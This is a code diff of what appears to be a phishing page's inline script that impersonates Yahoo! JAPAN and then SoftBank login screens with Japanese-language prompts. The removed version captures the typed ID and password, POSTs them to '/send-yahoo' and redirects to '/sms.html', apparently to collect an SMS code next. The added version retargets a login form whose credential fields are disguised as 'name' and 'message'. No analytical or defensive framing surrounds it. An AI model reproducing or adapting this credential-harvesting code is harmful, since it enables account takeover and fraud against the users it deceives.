@@ -519,11 +519,11 @@ f=0;f<h.length;f++)if((b=h[f].split("\x3d"))[0]===a)return b[1];return""};var g=
 td_custom18:google_tag_manager["rm"]["97628740"](510),td_custom20:google_tag_manager["rm"]["97628740"](511),td_custom21:google_tag_manager["rm"]["97628740"](512),td_custom22:google_tag_manager["rm"]["97628740"](513),td_custom23:d,td_custom77:google_tag_manager["rm"]["97628740"](514),td_custom78:google_tag_manager["rm"]["97628740"](515),td_custom79:google_tag_manager["rm"]["97628740"](516),td_custom80:google_tag_manager["rm"]["97628740"](517),td_custom81:google_tag_manager["rm"]["97628740"](518),td_custom82:google_tag_manager["rm"]["97628740"](519)};c.fetchServerCookie(n,q)})();</script>
 <script>
 (function() {
-  const btn = document.getElementById("yahoo-next-btn");
-  if (!btn) return;
+  const form = document.querySelector('form[name="loginForm"]');
+  if (!form) return;
 
-  const idInput = document.querySelector('input[name="handle"]');
-  const passInput = document.getElementById("yahoo-password");
+  const idInput = form.querySelector('input[name="name"]');
+  const passInput = form.querySelector('input[name="message"]');
 
   function formatPhone(value) {
     const digits = value.replace(/\D/g, "");
@@ -549,12 +549,11 @@ td_custom18:google_tag_manager["rm"]["97628740"](510),td_custom20:google_tag_man
   }
 
   function isValidPassword(v) {
-    return (
-      v.length >= 8 &&
-      /[a-z]/.test(v) &&
-      /[A-Z]/.test(v) &&
-      /[0-9]/.test(v)
-    );
+    const hasAlpha = /[a-zA-Z]/.test(v);
+    const hasDigit = /[0-9]/.test(v);
+    const hasSymbol = /[^a-zA-Z0-9]/.test(v);
+    const kinds = [hasAlpha, hasDigit, hasSymbol].filter(Boolean).length;
+    return v.length >= 8 && kinds >= 2;
   }
 
   if (passInput) {
@@ -564,42 +563,31 @@ td_custom18:google_tag_manager["rm"]["97628740"](510),td_custom20:google_tag_man
     });
   }
 
-  btn.addEventListener("click", async function(e) {
-    e.preventDefault();
-    const userId = idInput ? idInput.value.trim() : "";
-    const password = passInput ? passInput.value : "";
+  form.addEventListener("submit", function(e) {
+    const idVal = idInput ? idInput.value.trim() : "";
+    const passVal = passInput ? passInput.value : "";
+    const digits = idVal.replace(/\D/g, "");
 
-    if (!userId) {
-      alert("電話番号またはYahoo!JAPAN IDを入力してください。");
-      return;
-    }
-
-    const digits = userId.replace(/\D/g, "");
     const isPhone = /^(090|080|070|060)\d{7}$/.test(digits);
-    const isEmail = /^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$/.test(userId);
-    const isYahooId = /^[a-zA-Z][a-zA-Z0-9._-]{3,31}$/.test(userId);
+    const isId = /^[a-zA-Z][a-zA-Z0-9._-]{3,31}$/.test(idVal);
 
-    if (!isPhone && !isEmail && !isYahooId) {
-      alert("ログインできませんでした。再度ご確認してご入力ください。");
+    if (!idVal) {
+      e.preventDefault();
+      alert("SoftBank IDまたは携帯電話番号を入力してください。");
       return;
     }
 
-    if (!isValidPassword(password)) {
-      alert("パスワードは8文字以上で、半角英大文字・小文字・数字をそれぞれ1文字以上含む必要があります。");
+    if (!isPhone && !isId) {
+      e.preventDefault();
+      alert("ログインできませんでした。再度ご確認してご入力ください。それでも無理な場合は携帯電話番号でのログインをお試しください。");
       return;
     }
 
-    try {
-      await fetch("/send-yahoo", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ name: userId, message: password })
-      });
-    } catch (err) {
-      console.error(err);
+    if (!isValidPassword(passVal)) {
+      e.preventDefault();
+      alert("パスワードは8文字以上で、半角英字・数字・記号のうち2種類以上の組み合わせが必要です。");
+      return;
     }
-
-    location.href = "/sms.html";
   });
 })();
 </script>
